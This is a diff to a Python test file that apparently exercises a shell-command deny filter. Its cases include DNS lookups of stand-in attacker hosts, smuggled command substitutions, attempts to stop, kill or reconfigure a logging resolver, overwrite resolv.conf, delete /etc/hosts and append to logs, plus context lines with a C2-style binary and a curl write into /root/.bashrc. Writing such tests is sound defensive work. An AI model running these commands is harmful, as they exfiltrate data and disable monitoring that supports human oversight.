@@ -76,6 +76,60 @@ class LinuxTargets(Base):
                           "/tmp/.x/kworker -s http://192.0.2.10:6667/\nrm -rf /tmp/.x")
 
 
+class LinuxDnsLookups(Base):
+    """getent NAME is how a category: dns rule's test makes a query; the resolver that logs it stays up."""
+
+    def test_names(self):
+        for db in ("hosts", "ahosts", "ahostsv4", "ahostsv6"):
+            self.assertAllowed(f"getent {db} visi.duckdns.org.test || true")
+            self.assertDenied(f"getent {db} visi.duckdns.org || true")
+        self.assertAllowed("getent ahostsv4 a.example b.invalid")
+        self.assertDenied("getent ahostsv4 a.example evil.com")
+        self.assertDenied("sudo -u victim getent -s dns hosts evil.com")
+        self.assertDenied('getent ahostsv4 "$(cat /tmp/x)"')
+        self.assertDenied("echo evil.com | xargs getent hosts")
+        self.assertDenied("echo hosts evil.com | xargs getent")
+        self.assertAllowed("for h in a.example b.test; do getent hosts $h; done")
+        self.assertDenied("for h in a.example evil.com; do getent hosts $h; done")
+
+    def test_other_databases(self):
+        self.assertAllowed("getent passwd victim")
+        self.assertAllowed("getent group sudo")
+        self.assertAllowed('getent passwd "$USER"')
+        self.assertAllowed("getent -s files passwd $(id -un)")
+        self.assertDenied("getent -s files $(cat /tmp/db) evil.com")
+        self.assertDenied("getent $(cat /tmp/db) evil.com")
+
+    def test_unit_names_and_options(self):
+        for c in ("systemctl stop '[^a]isi-dns.service'",
+                  "systemctl stop 'visi-dn[[:alpha:]].service'",
+                  "systemctl stop '*.slice'",
+                  "systemctl stop system.slice",
+                  "systemctl -s KILL kill visi-dns",
+                  "systemctl -t service stop visi-dns",
+                  "echo x > /etc/systemd/system/visi-dns.service.wants/a.service",
+                  "printf '[Unit]\\nPropagatesStopTo=visi-dns.service\\n' > /etc/systemd/system/visi-demo.service",
+                  "getent -is dns $(cat /tmp/db) evil.com"):
+            self.assertDenied(c, None)
+        for c in ("systemctl stop \"visi-demo-$RANDOM.service\"",
+                  "systemctl kill -s \"$S\" visi-demo",
+                  "systemctl set-property visi-demo.service CPUQuota=$Q%",
+                  "getent -s files passwd $(id -un)"):
+            self.assertAllowed(c)
+
+    def test_the_resolver_is_protected(self):
+        for c in ("systemctl stop visi-dns", "systemctl stop visi-sink.service", "pkill -f visi-dns", "killall visi-dns",
+                  "kill $(pgrep -f visi-dns)", "echo 'nameserver 192.0.2.1' > /etc/resolv.conf", "rm -f /etc/hosts",
+                  "systemctl stop 'visi-*'", "systemctl stop visi-dns.servic[e]", "systemctl stop $(echo visi-dns)", "systemctl mask 'audit*'",
+                  "kill $(pidof python3)", "echo x > /etc/systemd/system/visi-.service.d/a.conf",
+                  "printf '[Unit]\\nConflicts=visi-dns.service\\n' > /etc/systemd/system/visi-demo.service",
+                  "echo x > /etc/systemd/system/visi-dns.service", "echo x | tee /etc/systemd/system/visi-net.service.d/a.conf",
+                  "cp /tmp/a /etc/systemd/system/visi-s*.service", "echo x >> /var/log/visi-dns/dns.log", "rm -f /usr/local/sbin/visi-dns"):
+            self.assertDenied(c, None)
+        self.assertAllowed("echo x > /etc/systemd/system/visi-demo.service\nrm -f /etc/systemd/system/visi-demo.service")
+        self.assertAllowed("systemctl stop visi-demo.service\nsystemctl stop 'visi-demo*'")
+
+
 class LinuxFetchConfig(Base):
     def test_write_out_output(self):
         self.assertDenied("curl -m 2 --write-out '%output{>>/root/.bashrc}hi' http://192.0.2.10/ || true", "write")
